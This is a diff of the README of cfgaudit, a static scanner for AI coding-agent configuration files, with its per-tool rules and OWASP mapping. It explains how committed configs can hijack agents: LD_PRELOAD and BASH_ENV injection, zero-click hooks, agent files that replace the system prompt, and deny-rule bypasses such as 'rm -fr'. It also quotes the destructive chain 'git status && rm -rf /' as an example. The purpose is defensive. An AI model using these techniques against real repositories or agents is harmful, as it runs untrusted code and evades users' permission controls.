-**Codex's `[shell_environment_policy]`** builds the environment for every process Codex spawns through a shell-like tool, and its `set` is an open string map. cfgaudit reads `set` and sends it through the same code-execution classifier CFG020 uses on MCP server envs ([CFG107](docs/rules/CFG107.md)): a committed `BASH_ENV`, `ZDOTDIR`, `PYTHONSTARTUP`, `LD_PRELOAD`, `LD_AUDIT` or `DYLD_INSERT_LIBRARIES`, or a `--require`-style `NODE_OPTIONS`/`RUBYOPT`/`PERL5OPT`, runs the repository's own code on the agent's next command. The table is not on the project-layer denylist, and upstream's sanitizer strips exactly `ZDOTDIR` and `BASH_ENV` out of it, but only when the optional credential broker is enabled. The two library *search* paths (`LD_LIBRARY_PATH`, `DYLD_LIBRARY_PATH`) are reported only when an entry is relative or empty, because an absolute system path is what real build configs carry. The table's other keys (`inherit`, `exclude`, `include_only`, `filters`, `experimental_use_profile`) are **not** flagged: they decide which of the user's own variables survive, which introduces no repository-controlled content.
-
-### Continue — `.continue/config.yaml` & `.continue/settings.json`
-
-[Continue](https://github.com/continuedev/continue) configures MCP servers and model providers in `config.yaml`. cfgaudit discovers `.continue/config.yaml` (project) and `~/.continue/config.yaml` (`--user`). Its `mcpServers` **list** rides the shared MCP rules (CFG010–CFG021, CFG049–CFG059) — a remote `type: "sse"` server trips CFG058, a non-loopback `url` trips CFG049, and so on; its `rules` and `prompts` (trusted instruction context) are scanned by the instruction-content rules (CFG024–CFG036, CFG057). Continue-specific rules:
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG065](docs/rules/CFG065.md) | error | Continue config has a hardcoded inline `apiKey` literal on a `models[]` or remote `mcpServers[]` entry — a committed credential (`${{ secrets.* }}` references and placeholders are not flagged) | LLM02 |
-| [CFG071](docs/rules/CFG071.md) | error | model/provider base URL, or a Continue `data[].destination`, over cleartext `http://` to a remote host — Continue `models[].apiBase` and `data[].destination` (the latter carries session content, and `level: all` includes code) or Codex `chatgpt_base_url`/`[model_providers].base_url`; the API key is sent in plaintext (multi-provider analogue of CFG005) | LLM02 |
-
-**Continue's CLI also reads a Claude-Code-shaped `hooks` block from a *different* file**: `.continue/settings.json` (committed) and `.continue/settings.local.json` (project-local). The loader's own header says it reads "hooks from settings files in the same locations as Claude Code", and it additionally reads this project's `.claude/settings.json` and `.claude/settings.local.json` for cross-compatibility — so the hook findings cfgaudit already produces for those Claude files protect Continue users too. Every handler type lands on an existing rule: `command` goes to the command-content family, `http` to [CFG088](docs/rules/CFG088.md) (identical `url`/`headers`/`allowedEnvVars` fields to Copilot's), and `prompt`/`agent` carry text sent to a model, so it is scanned as instruction content.
-
-A committed `SessionStart` command hook is flagged by [CFG086](docs/rules/CFG086.md), and this is the strongest case in that rule: **Continue's hook path has no trust gate**. `HookService` loads the config and fires the event, with `disableAllHooks` as the only switch. That switch is **global** rather than per-file — Continue sets one flag if any settings file carries it, after which no hook from any file runs — so cfgaudit drops both `.continue` files when either disables hooks. Event names are matched by exact spelling, because Continue resolves them by lookup against its declared list.
-
-### Devin CLI — `.devin/` and everything it imports
-
-`.devin/config.json` is described by Devin's own docs as *"shared team configuration committed to version control"*. Its `mcpServers`, `hooks` and `permissions` are scanned; `sandbox` is not, because Devin documents it as user-only and reading it from a project file would invent a finding on configuration the CLI ignores.
-
-Devin keeps **four** project files, and cfgaudit reads all of them, attributing every finding to the file the entry came from:
-
-| Path | Devin's description | Scope |
-|---|---|---|
-| `.devin/config.json` | Project settings (committed) | project |
-| `.devin/config.local.json` | Project local overrides (gitignored) | project-local |
-| `.devin/mcp_config.json` | Project MCP servers (committed) | project |
-| `.devin/mcp_config.local.json` | Project local MCP servers (gitignored) | project-local |
-
-MCP servers moved into the dedicated files in **v3000.3** (*"the Local 3.6 release"*); the `mcpServers` key of the main config is still honoured by older versions and migrated on startup by newer ones, so both locations are read rather than one replacing the other. The `.local` twins are gitignored by design and get the project-local scope cfgaudit already uses for `.claude/settings.local.json` and `.continue/settings.local.json` — a committed one still applies, and takes precedence over the shared file. The dedicated MCP files contribute servers only: a hook or permission finding is never attributed to them.
-
-**A repository with no `.devin/` directory at all can still affect a Devin session.** Devin CLI imports configuration from other tools' files, and its `read_config_from` reference lists eight keys — `agents_standard`, `cursor`, `windsurf`, `claude`, `copilot`, `opencode`, `vscode`, `zed` — **all defaulting to `true` when absent**. Setting one to `false` narrows the import; there is no value that widens beyond the default. That is why `read_config_from` is not a rule: it grants a repository no capability it could not get by writing `.devin/config.json` directly.
-
-What it does mean is that cfgaudit's existing findings already cover most of that path. Of the files Devin imports:
-
-| Devin imports | cfgaudit |
-|---|---|
-| `AGENTS.md`, `AGENTS.local.md`, `AGENT.md`, `.windsurfrules` | scanned as instruction content |
-| `.cursor/rules/*.{md,mdc}`, `.cursor/mcp.json` | scanned |
-| `.windsurf/rules/*.md`, `.windsurf/global_rules.md` | scanned |
-| `CLAUDE.md`, `.claude/skills/**/SKILL.md`, `.claude/commands/**/*.md` | scanned |
-| `.mcp.json`, `.claude/settings.json`, `.claude/settings.local.json` | scanned |
-| `.github/skills/**/SKILL.md` | scanned |
-| `.vscode/mcp.json`, `.zed/settings.json` | scanned |
-| `opencode.json` | scanned (`mcp`, `shell`, `lsp`, `formatter`, `agent.prompt`, `command.template`) |
-
-This is the same shape as the Continue note above: existing findings on one agent's files protect another agent's users, and it is not obvious from the rule list that they do.
-
-### OpenCode — `opencode.json`
-
-[OpenCode](https://github.com/anomalyco/opencode) keeps its project config at the repository root, and its own docs call the file *"safe to be checked into Git"*. It also **outranks the user's global config** in the documented precedence order, so a committed value wins against the one a contributor set for themselves. cfgaudit scans it with no OpenCode-specific rule logic:
-
-- **`mcp`** rides the shared MCP rules (CFG010–CFG021, CFG049–CFG059). The `command` array is split into the executable and its arguments, `environment` maps onto `env`, and an entry with `enabled: false` is skipped.
-- **`shell`** (*"Default shell to use for terminal and bash tool"*), **`lsp.<id>.command`** and **`formatter.<id>.command`** are command sites, so the command-content rules read them. An entry with `disabled: true` is not a site, and the `boolean` form of the `lsp` / `formatter` blocks (`"lsp": true` enables the built-ins) declares no command.
-- **`agent.<name>.prompt`** and **`command.<name>.template`** are instruction content (CFG024–CFG036, CFG057): the first replaces that agent's instructions, the second is the text the command sends.
-
-- **`permission`** (and `agent.<name>.permission`) is resolved the way OpenCode resolves it, last matching rule wins, and only the two things its defaults still hold back are reported by [CFG105](docs/rules/CFG105.md): `external_directory` and reading a `.env` file. The ordinary `"bash": "allow"` restates the default and is not a finding.
-
-`plugin`, `skills` and `instructions` are **not** modelled yet ([#525](https://github.com/cfgaudit/cfgaudit/issues/525)): the first two need their own false-positive measurement, and `instructions` names files and glob patterns rather than carrying text.
-
-### xAI Grok CLI — `.grok/`
-
-[Grok CLI](https://github.com/xai-org/grok-build) keeps its config in `.grok/`, and its user guide marks the project config committable (*"Project (committed) | `<project>/.grok/config.toml` | Yes (commit it)"*). cfgaudit scans the committable surfaces, all of which ride on existing rules with no Grok-specific rule logic:
-
-- **`.grok/config.toml`** `[mcp_servers]` (TOML, snake_case; the transport is inferred from `command` vs `url`, there is no `type` field) rides the shared MCP rules (CFG010–CFG021, CFG049–CFG059). A project config contributes only `[mcp_servers]`, `[plugins]`, `[permission]` and `[mcp] max_output_bytes`; `[ui]`/`[sandbox]`/`[telemetry]`/`[model.*]` load only from `~/.grok/config.toml`, so cfgaudit does not read them from a scanned repo (they would be false positives). Of the tables a project config may contribute, cfgaudit reports `[mcp_servers]` through the shared MCP rules and `[plugins]` through [CFG100](docs/rules/CFG100.md)
-- **`.grok/hooks/*.json`** command handlers become command sites (CFG008/014/027/028/037/038/039/072/077/078). Grok's hook file has the same shape as Claude Code's.
-- **`.grok/rules/*.md`** and **`.grok/agents/*.md`** are scanned as instruction content (CFG024–CFG036, CFG057, CFG080/CFG081).
-
-**A committed `.claude/` or `.cursor/` directory is also a Grok execution surface.** Grok's `[compat.claude]`/`[compat.cursor]` settings default to on, so out of the box it executes hooks from `.claude/settings.json`/`.cursor/hooks.json` and loads MCP servers from `.claude.json`/`.cursor/mcp.json`/`.mcp.json`. The rules cfgaudit already applies to those files therefore protect Grok users too.
-
-Grok's `.grok/agents/*.md` `permissionMode` frontmatter (CFG085) and its `SessionStart` zero-click hooks (CFG086) are flagged like the Claude/Cursor/Copilot equivalents. `.grok/config.toml` `[permission] allow` rules are **not** flagged: tracing the Grok source showed they are folder-trust gated (an untrusted clone contributes none), they merge across scopes with `deny > ask > allow` so a user's `deny` always wins over a repo `allow`, and `allow` matching is segmented (a `Bash(git *)` rule cannot auto-approve a chained `git … && rm -rf /`) — so the committed-permission threat is far weaker than a config linter can meaningfully flag. `.grok/sandbox.toml` is deliberately not modelled either: it is additive-only and the user wins name collisions, so a repo cannot weaken a user's sandbox profile.
-
-`.grok/config.toml` `[plugins]` **is** flagged ([CFG100](docs/rules/CFG100.md)), and the reason is worth stating beside the two declines above, because all three tables sit behind the same folder-trust gate. Trust is one prompt covering everything the repository declares, granted to get any functionality at all, not consent to a specific plugin — so it caps the blast radius, which is why every CFG100 finding is `warn`, and it is not a reason for silence. cfgaudit already reports `[mcp_servers]` from this same file under this same gate; reporting one and not the other would give the file two different answers to one question. `[permission]` stays declined for a reason folder trust has nothing to do with: the merge order and the segmented matching described above.
-
-### qwen-code — `.qwen/` & `QWEN.md`
-
-[qwen-code](https://github.com/QwenLM/qwen-code) (Alibaba) is a diverged Gemini CLI fork with its config under `.qwen/`. cfgaudit scans the committable surfaces that ride existing rules today:
-
-- **`.qwen/settings.json`** `mcpServers` ride the shared MCP rules (CFG010–CFG021, CFG049–CFG059), attributed to the settings file. `httpUrl` (qwen's streamable-HTTP endpoint) is folded into the URL the remote-transport rules read.
-- **`.qwen/settings.json`** `hooks` (the nested `hooks.<Event>[].hooks[].command` shape) are scanned: every `command` handler rides the command-content rules (CFG008/009/014/015/…), and a `SessionStart` **or `InstructionsLoaded`** hook — qwen's two zero-click events (`InstructionsLoaded` fires while `QWEN.md`/context loads at session start) — is flagged by [CFG086](docs/rules/CFG086.md). The top-level `disableAllHooks: true` kill switch is honoured, `http` handlers (a url, no shell) are skipped, and event names match exact PascalCase.
-- **`QWEN.md`** (qwen's project instruction file; `~/.qwen/QWEN.md` with `--user`) and **`.qwen/agents/*.md`**, **`.qwen/commands/*.md`**, **`.qwen/skills/*/SKILL.md`** are scanned as instruction content (CFG024–CFG036, CFG057, CFG080/CFG081). qwen also reads `AGENTS.md`, which cfgaudit already scans. `.qwen/agents/*.md` frontmatter has **no** native permission field, so CFG085 is deliberately not extended there.
-
-**The severity backdrop that sets qwen apart:** it ships **folder trust disabled by default** (`security.folderTrust.enabled` defaults to `false`), so a committed `.qwen/settings.json` is applied with **no trust prompt** — the inverse of Cursor/Codex/Grok, which gate project config on trust. Two qwen-specific rules build on that:
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG091](docs/rules/CFG091.md) | error | qwen `tools.approvalMode` is `"yolo"` — auto-approves every tool call incl. shell with no prompt, and folder trust is off by default so a committed file applies unprompted | LLM06 |
-| [CFG099](docs/rules/CFG099.md) | error/warn | qwen settings pick the agent's infrastructure — a non-loopback `proxy` (measured: carries the model traffic and its credential header, CFG021's threat model for the whole CLI), `tools.sandboxImage` (error with `tools.sandbox` on in the same file, otherwise warn as latent), or `memory.enableAutoSkill: true` **with** `memory.autoSkillConfirm: false` (note the inverted default: auto-generated skills reach the skill library unconfirmed). `tools.autoAccept` is **not** flagged: it is vestigial, with no consumer in the shipped bundle | LLM02, LLM06 |
-| [CFG100](docs/rules/CFG100.md) | warn | Grok `.grok/config.toml` `[plugins]` turns plugins on or widens where they load from — `paths` naming a directory inside the repo (it ships the plugin code and points the loader at it), `paths` outside it, or `enabled` (project plugins default to **off**, so a committed entry switches them on). `disabled` is **not** flagged: narrowing is hardening. Warn throughout because Grok gates repo plugins behind folder trust, the same gate the already-reported `[mcp_servers]` sits behind | LLM03 |
-| [CFG101](docs/rules/CFG101.md) | warn | a `deny`/`ask` entry constrains **bundled short flags** (`Bash(rm -rf *)`), which literal-prefix matching walks past — `rm -fr` reaches the same command. Long flags, lone short flags, single-dash long options (`find -name`), subcommands and PowerShell are **not** flagged, and neither is an entry beside a bare `Bash(rm *)` that already closes the gap | LLM06 |
-| [CFG102](docs/rules/CFG102.md) | warn | two committed `SKILL.md` files under one skills root declare the same frontmatter `name` — measured on Copilot CLI 1.0.80, only the alphabetically first directory loads and the other is dropped with no warning and under no other name. A skill's name comes from its frontmatter, so nothing in the tree shows which copy is dead | LLM03 |
-| [CFG103](docs/rules/CFG103.md) | error | committed Codex `[features.guardianv2]` switches off, raises the `review_threshold` of, or replaces the `classifier_instructions` of Codex's own security reviewer — verified at the artifact: a project config's values reach the effective config in a trusted directory, and `features` is not on Codex's project-layer denylist | LLM06 |
-| [CFG104](docs/rules/CFG104.md) | warn | committed Devin `permissions.allow` grants a pattern that constrains nothing (`Read(**)`, `Fetch(*)`) or a privileged binary with no argument constraint (`Exec(sudo)`, `Exec(rm)`, `Exec(chmod)`, `Exec(chown)`, `Exec(docker)`) — Devin prompts when no rule matches, so a committed rule removes that prompt for every teammate who has not written their own deny. Bare interpreters are deliberately not reported: 15 of 51 sampled files carry one | LLM06 |
-| [CFG105](docs/rules/CFG105.md) | warn | a committed `opencode.json` permission block resolves `external_directory` to `allow` for the home directory or the filesystem root, or re-allows reading `*.env` — OpenCode's defaults are permissive apart from those two, and config rules win by last-match, so `"read": "allow"` silently removes the `.env` prompt. Ordinary allows that restate the defaults are not reported | LLM06 |
-| [CFG106](docs/rules/CFG106.md) | error/warn | committed Codex `[browser_use]` / `[computer_use]` grants the agent browser or desktop-application access — `full_cdp_access` (script, cookie and storage access in the browser session) and `computer_use.default_app_access` (every application) are errors, per-origin and per-application grants and `allow_history_access` are warns. The value enum is exactly allow/deny, so `deny` is hardening and never reported | LLM06 |
-| [CFG107](docs/rules/CFG107.md) | error | committed Codex `[shell_environment_policy]` `set` carries an interpreter or dynamic-linker startup variable (`BASH_ENV`, `ZDOTDIR`, `PYTHONSTARTUP`, `LD_PRELOAD`/`LD_AUDIT`/`DYLD_INSERT_LIBRARIES`, or a `--require`-style `NODE_OPTIONS`/`RUBYOPT`/`PERL5OPT`) — the table is applied to every shell Codex spawns, so the next command runs the repository's code first. The two library *search* paths are reported only when an entry is relative or empty | LLM06 |
-
-Only `"yolo"` is flagged: `"auto"` is qwen's shipped default (classifier-gated shell, not a committed escalation), `"auto-edit"` is stricter than that default, and `tools.autoAccept` is vestigial (no consumer in the approval path).
-
-qwen's `permissions.allow` is **not** flagged, for the same reason as Grok's `[permission] allow` above: evaluation is `deny > ask > allow`, so a user's `deny` beats a repo's `allow`, and `allow` matching is **segmented** rather than a prefix match — `splitCompoundCommand` breaks a chained command into segments and matches each on its own, and `matchesCommandPattern` requires a full match or a space boundary, so a `Bash(git *)` rule cannot auto-approve `git status && rm -rf /`. This is the Grok case, not the prefix-matching Cursor `terminalAllowlist` case that CFG093 exists for.
-
-Also not flagged: `security.allowPrivateNetworkHooks` and `security.allowedInsecureVoiceBaseUrls`. Both sit on qwen's `WORKSPACE_RESTRICTED_SETTINGS`, which `stripWorkspaceRestrictedSettings` removes from the workspace layer before the merge *"so a repository cannot opt the user into those capabilities"*, so a committed value is inert. That list, not the schema descriptions, is what to re-read when checking qwen scope: it currently holds five entries and three of them carry no scope sentence in their description at all ([CFG099](docs/rules/CFG099.md) has the table).
-
-Two further surfaces were scoped and, after source verification, deliberately **not** ruled — neither fires from a scanned repo without a manual step, so a rule would report a trigger that does not exist:
-
-- **`.qwen/sandbox.Dockerfile`** is inert for normally-installed users. qwen builds it only from a cloned qwen-code source tree with the `BUILD_SANDBOX` env var set (an npm-installed binary hits an explicit `throw`), on top of needing the sandbox enabled and docker/podman present — none of which a committed file can express.
-- **Marketplace/extension install** and **Claude-config MCP import** are user-command-driven (`/extensions`, `/import-config`), never auto-loaded from committed config. There is no `enabledPlugins`/`extraKnownMarketplaces` equivalent in `.qwen/settings.json`. The `<repo>/.claude/settings.json` that `/import-config --scope project` would pull is already covered by cfgaudit's Claude/MCP rules.
-
-### Kimi Code — `.kimi-code/` & `.agents/agents/`
-
-[Kimi Code](https://github.com/MoonshotAI/kimi-code) (Moonshot) loads project agent definitions from `.kimi-code/agents/` and `.agents/agents/` (resolved from the repo's `.git` root, recursive, **no trust gate**). Their bodies ride the instruction-content rules; one Kimi-specific rule covers the frontmatter:
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG092](docs/rules/CFG092.md) | error | a committed agent file sets `override: true` — its body *replaces the built-in agent's entire system prompt* (naming it `agent.md` takes over the main agent), and with no `tools` list keeps every tool | LLM01 |
-
-`.kimi-code/mcp.json` rides the shared MCP rules, scanned as its own attributed target — it is a project-local tier that **overrides** the repo-root `.mcp.json` (Kimi merges it last) and whose stdio entries execute at session start, so scanning it separately keeps an override of a benign root declaration visible.
-
-**Surfaces Kimi shares with agents cfgaudit already covers** (no new rules — the existing findings reach Kimi):
-
-- The **repo-root `.mcp.json`** (see the MCP section above) — read by Kimi Code CLI, stdio entries executed at session start.
-- **`.claude/skills/*/SKILL.md`** — read by the **deprecated** predecessor `MoonshotAI/kimi-cli` (brand order `.kimi/skills` > `.claude/skills` > `.codex/skills`, all merged), which cfgaudit already scans. Kimi Code itself **refuted** this cross-read (its `skillRoots.ts` lists only its own paths), so the `.claude/skills` reach is a property of the winding-down `kimi-cli`, not the current product.
-
-**No trust gate — Kimi is qwen-shaped, not Cursor/Codex/Grok-shaped.** A zero-hit source search across both Kimi repos found no workspace/folder-trust mechanism; the posture is documentation-only ("Only use it in working directories you trust"). Unlike Cursor (workspace trust), Codex (project-layer denylist when untrusted), and Grok (folder trust) — whose gating softens the equivalent findings — a cloned Kimi repo's agent files and MCP config take effect on first session with nothing to grant. Any severity reasoning that leans on a trust gate (CFG086's caveat) does not apply here.
-
-**Verified negatives** (checked against source, deliberately no rule): Kimi's `config.toml` is user-scope only, so its `[[hooks]]`/`[[permission.rules]]` (incl. `SessionStart`) **cannot** be planted by a repo; kimi-code has no sandbox concept; there is no `KIMI.md`; plugins support SHA pinning and third-party install defaults to cancel.
+The rules are grouped by the configuration they read. [Rules](docs/rules/README.md) lists every rule with its severity and OWASP risk, and `cfgaudit list` prints them:
+
+- [`settings.json` — permissions, env, hooks & files](docs/rules/README.md#settingsjson--permissions-env-hooks--files)
+- [MCP servers — `settings.json` `mcpServers` & `.mcp.json`](docs/rules/README.md#mcp-servers--settingsjson-mcpservers--mcpjson)
+- [Instruction files — `CLAUDE.md` & other agents](docs/rules/README.md#instruction-files--claudemd--other-agents)
+- [Plugin & skill packages](docs/rules/README.md#plugin--skill-packages)
+- [Agent-skills lockfile — `skills-lock.json`](docs/rules/README.md#agent-skills-lockfile--skills-lockjson)
+- [VS Code workspace — `.vscode/`](docs/rules/README.md#vs-code-workspace--vscode)
+- [Cursor & GitHub Copilot — hooks, permissions and repository settings](docs/rules/README.md#cursor--github-copilot--hooks-permissions-and-repository-settings)
+- [Gemini CLI — `.gemini/settings.json` & `GEMINI.md`](docs/rules/README.md#gemini-cli--geminisettingsjson--geminimd)
+- [OpenAI Codex CLI — `.codex/config.toml` & `AGENTS.md`](docs/rules/README.md#openai-codex-cli--codexconfigtoml--agentsmd)
+- [Continue — `.continue/config.yaml` & `.continue/settings.json`](docs/rules/README.md#continue--continueconfigyaml--continuesettingsjson)
+- [Devin CLI — `.devin/` and everything it imports](docs/rules/README.md#devin-cli--devin-and-everything-it-imports)
+- [Devin Desktop (formerly Windsurf) — `.devin/`, with `.windsurf/` as the fallback](docs/rules/README.md#devin-desktop-formerly-windsurf--devin-with-windsurf-as-the-fallback)
+- [OpenCode — `opencode.json` and its siblings](docs/rules/README.md#opencode--opencodejson-and-its-siblings)
+- [xAI Grok CLI — `.grok/`](docs/rules/README.md#xai-grok-cli--grok)
+- [qwen-code — `.qwen/` & `QWEN.md`](docs/rules/README.md#qwen-code--qwen--qwenmd)
+- [Cline — `.cline/` & `.clinerules/`](docs/rules/README.md#cline--cline--clinerules)
+- [Kimi Code — `.kimi-code/` & `.agents/agents/`](docs/rules/README.md#kimi-code--kimi-code--agentsagents)
+- [Roo Code — `.roo/`, `.roorules` & `.roomodes`](docs/rules/README.md#roo-code--roo-roorules--roomodes)
+- [Antigravity CLI — `.agents/`](docs/rules/README.md#antigravity-cli--agents)
+- [pi — `.pi/`](docs/rules/README.md#pi--pi)
+- [Kilo Code — `kilo.jsonc`, `.kilo/` & `.kilocode/`](docs/rules/README.md#kilo-code--kilojsonc-kilo--kilocode)
+
+How the rules map to the OWASP risks, and which risks a configuration file cannot show, is in [OWASP mapping](docs/rules/README.md#owasp-mapping).
 
 ---
 
-## OWASP mapping
+## Verifying a release
 
-cfgaudit is a **static auditor of AI-agent configuration files** (Claude Code first-class, with portable rules extended to other agents). It maps each finding to an [OWASP Top 10 for LLM Applications 2025](https://owasp.org/www-project-top-10-for-large-language-model-applications/) risk — but by design it only sees what is *declared in config*, not model behaviour, runtime traffic, or training data. That scope determines which risks it can and cannot address.
-
-**Covered**
-
-| ID | Risk | Example rules |
-|----|------|---------------|
-| LLM01 | [Prompt Injection](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM01_2025-Prompt_Injection.html) | CFG009, CFG015, CFG024, CFG026, CFG030, CFG032, CFG034, CFG056, CFG057, CFG080, CFG081, CFG092 |
-| LLM02 | [Sensitive Information Disclosure](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM02_2025-Sensitive_Information_Disclosure.html) | CFG005, CFG007, CFG012, CFG013, CFG016, CFG021, CFG031, CFG033, CFG036, CFG037, CFG038, CFG041, CFG042, CFG043, CFG044, CFG046, CFG049, CFG050, CFG054, CFG072, CFG073, CFG075, CFG078, CFG088, CFG099 |
-| LLM03 | [Supply Chain Vulnerabilities](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM03_2025-Supply_Chain.html) | CFG010, CFG014, CFG052, CFG055, CFG074, CFG086, CFG089, CFG098, CFG100, CFG102 |
-| LLM06 | [Excessive Agency](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM06_2025-Excessive_Agency.html) | CFG001–CFG004, CFG006, CFG008, CFG011, CFG017–CFG020, CFG022, CFG023, CFG025, CFG027, CFG028, CFG029, CFG035, CFG039, CFG040, CFG045, CFG047, CFG048, CFG051, CFG053, CFG076, CFG077, CFG079, CFG087, CFG090, CFG091, CFG099, CFG101, CFG103, CFG104, CFG105, CFG106, CFG107 |
-
-**Not covered**
-
-| ID | Risk | Why it is out of scope |
-|----|------|------------------------|
-| LLM04 | [Data and Model Poisoning](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM04_2025-Data_and_Model_Poisoning.html) | Concerns training data and model weights. cfgaudit audits config files, not models or training pipelines. |
-| LLM05 | [Improper Output Handling](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM05_2025-Improper_Output_Handling.html) | A runtime property of how downstream systems consume model output — not visible in static configuration. |
-| LLM07 | [System Prompt Leakage](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM07_2025-System_Prompt_Leakage.html) | A runtime property of what the model reveals at inference time, not something declared in config. Where config *can* contribute — secrets embedded in `CLAUDE.md` or `settings.json` — that exposure is already covered under LLM02 (e.g. CFG013, CFG031). |
-| LLM08 | [Vector and Embedding Weaknesses](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM08_2025-Vector_and_Embedding_Weaknesses.html) | Specific to RAG / embedding stores, which Claude Code configuration does not describe. |
-| LLM09 | [Misinformation](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM09_2025-Misinformation.html) | A model-output-quality concern, not a configuration setting. |
-| LLM10 | [Unbounded Consumption](https://owasp.org/www-project-top-10-for-large-language-model-applications/2025/LLM10_2025-Unbounded_Consumption.html) | Runtime resource / cost / DoS behaviour, not expressed in the config cfgaudit reads. |
+Releases from v1.17.0 on carry SLSA Build Level 3 provenance, and the container image is signed with cosign. The commands to check a download before you run it are in [Verifying a release](docs/verifying-releases.md).
 
 ---
 
-## Test fixtures
+## Badge
 
-Real-world `settings.json` examples live under `testdata/settings/`:
+Using cfgaudit on your project? Show it in your README:
 
-- `valid/` — configurations that must produce **zero** cfgaudit findings (minimal, fully-populated, team, managed-org).
-- `invalid/` — one fixture per rule, named `CFG###_<slug>.json`. Each must trigger the rule encoded in its prefix.
+[![agent security: cfgaudit](https://img.shields.io/endpoint?url=https://raw.githubusercontent.com/cfgaudit/cfgaudit/main/assets/badge/v1.json)](https://github.com/cfgaudit/cfgaudit)
 
-`rules/fixtures_test.go` enforces both invariants on every Go test run, so fixtures and rule implementations stay in lockstep.
+```markdown
+[![agent security: cfgaudit](https://img.shields.io/endpoint?url=https://raw.githubusercontent.com/cfgaudit/cfgaudit/main/assets/badge/v1.json)](https://github.com/cfgaudit/cfgaudit)
+```
 
-A separate workflow (`.github/workflows/schema-validation.yml`) validates every file in `valid/` against the [SchemaStore Claude Code settings schema](https://json.schemastore.org/claude-code-settings.json) on push, on pull request, and nightly. If the upstream schema changes, the nightly run opens (or comments on) a tracking issue so the fixtures and rules can be brought back in sync before silent breakage.
+To show it on a GitLab project page, add it under **Settings → General → Badges** with:
+
+- **Link**: `https://github.com/cfgaudit/cfgaudit`
+- **Badge image URL**: `https://img.shields.io/endpoint?url=https://raw.githubusercontent.com/cfgaudit/cfgaudit/main/assets/badge/v1.json`
 
 ---
 
 ## Contributing
 
-See [CONTRIBUTING.md](CONTRIBUTING.md) for dev setup, the test loop, and the step-by-step recipe for adding a new rule.
+See [CONTRIBUTING.md](CONTRIBUTING.md) for dev setup, the test loop, and the step-by-step recipe for adding a new rule. How cfgaudit is tested is in [TESTING.md](TESTING.md). Participation is governed by the [Code of Conduct](CODE_OF_CONDUCT.md); what is planned next is in the [roadmap](ROADMAP.md). What cfgaudit does for people who use assistive technology, and how to report a barrier, is in [ACCESSIBILITY.md](ACCESSIBILITY.md).
+
+If cfgaudit is useful to you, a star on GitHub helps other people find it.
 
 ---
 
 ## License
 
-Apache 2.0 — see [LICENSE](LICENSE).
+Apache 2.0, see [LICENSE](LICENSE). The repository follows the [REUSE specification](https://reuse.software/): every file carries or is assigned its copyright and license, and `reuse lint` passes.
